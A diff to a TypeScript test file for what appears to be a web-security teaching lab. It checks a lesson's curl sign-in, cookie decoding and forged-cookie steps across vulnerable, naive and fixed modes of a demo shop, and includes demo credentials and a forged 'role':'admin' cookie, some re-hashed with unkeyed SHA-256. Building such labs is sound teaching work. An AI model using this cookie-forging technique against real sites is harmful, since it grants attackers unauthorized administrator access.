@@ -19,8 +19,9 @@ const ANNA = { customer: "anna.berg", secret: "midsommar-pole-7" }; // secret-sc
 const ADMIN = { customer: "admin", secret: "nordvik-admin-demo-only" }; // secret-scan:allow
 const COOKIE = "nordvik_profile";
 const path = (mode: Mode) => `/v/${ID}/${mode}/`;
-const signInCurl = (mode: Mode) => `curl -s -o /dev/null -D - -d 'customer=anna.berg&secret=midsommar-pole-7' http://10.68.0.11:3000/v/${ID}/${mode}/login`;
-const decode = (value: string) => `/opt/tools/cookie-json.py decode ${value}`;
+const signInCurl = (mode: Mode) => `curl -s -o /dev/null -D - -c ~/${ID}-${mode}.jar -d 'customer=anna.berg&secret=midsommar-pole-7' http://10.68.0.11:3000/v/${ID}/${mode}/login`;
+/** Decodes the cookie the mode's sign-in kept in its jar: no fence holds a cookie's value. */
+const decode = (mode: Mode) => `/opt/tools/cookie-json.py decode "$(/opt/tools/jar-cookie.py ~/${ID}-${mode}.jar ${COOKIE})"`;
 const stash = (mode: Mode, sha = false) => `/opt/tools/use-cookie.py ${ID}/${mode} "$(/opt/tools/cookie-json.py encode '{"customer":"anna.berg","role":"admin"}'${sha ? " --sha256" : ""})"`;
 const ANNA_NAIVE = `${UNSIGNED_COOKIE.anna}.48d13541381ea4b11b4b16cd9e4466d19a000a347194bd41d95029096fa78e64`;
 const OFFICE = new RegExp(`<h1>${UNSIGNED_COOKIE_OFFICE}</h1>`);
@@ -72,10 +73,10 @@ function assertRefused(mode: Mode, landing: PageResult, final: PageResult): void
 test("the lesson's fences are the brief's: the sign-in curl, decode, the forged stash and the landing, per mode", async () => {
   assert.deepEqual(await demoFences(LESSON), [
     signInCurl("vulnerable"),
-    decode(UNSIGNED_COOKIE.anna),
+    decode("vulnerable"),
     stash("vulnerable"),
     signInCurl("naive"),
-    decode(ANNA_NAIVE),
+    decode("naive"),
     stash("naive"),
     stash("naive", true),
     signInCurl("fixed"),
@@ -124,7 +125,7 @@ test("vulnerable: the curl shows Anna's cookie, decode reads her JSON, and the f
   const headers = await attacker(signInCurl("vulnerable"));
   assert.match(headers, /^HTTP\/1\.1 303 See Other\r?$/m);
   assert.match(headers, new RegExp(`^Set-Cookie: ${COOKIE}=${UNSIGNED_COOKIE.anna}; Path=/v/${ID}/vulnerable/; HttpOnly; SameSite=Lax\\r?$`, "m"));
-  assert.equal((await attacker(decode(UNSIGNED_COOKIE.anna))).trim(), '{"customer":"anna.berg","role":"customer"}');
+  assert.equal((await attacker(decode("vulnerable"))).trim(), '{"customer":"anna.berg","role":"customer"}');
   const trace = await traceCursor(ID, "shop", "vulnerable");
   const { landing } = await land("vulnerable", false);
   assert.equal(landing.status, 200);
@@ -138,7 +139,7 @@ test("vulnerable: the curl shows Anna's cookie, decode reads her JSON, and the f
 test("naive: decode shows the hash part; the plain forged cookie is refused (Please sign in again.), the one with the SHA-256 recomputed opens the back office", async () => {
   const headers = await attacker(signInCurl("naive"));
   assert.match(headers, new RegExp(`^Set-Cookie: ${COOKIE}=${ANNA_NAIVE}; Path=/v/${ID}/naive/; HttpOnly; SameSite=Lax\\r?$`, "m"));
-  assert.equal((await attacker(decode(ANNA_NAIVE))).trim(), '{"customer":"anna.berg","role":"customer"}\nhash: 48d13541381ea4b11b4b16cd9e4466d19a000a347194bd41d95029096fa78e64 (SHA-256 of the base64 part, no key)');
+  assert.equal((await attacker(decode("naive"))).trim(), '{"customer":"anna.berg","role":"customer"}\nhash: 48d13541381ea4b11b4b16cd9e4466d19a000a347194bd41d95029096fa78e64 (SHA-256 of the base64 part, no key)');
   const trace = await traceCursor(ID, "shop", "naive");
   const plain = await land("naive", false);
   assertRefused("naive", plain.landing, plain.final);
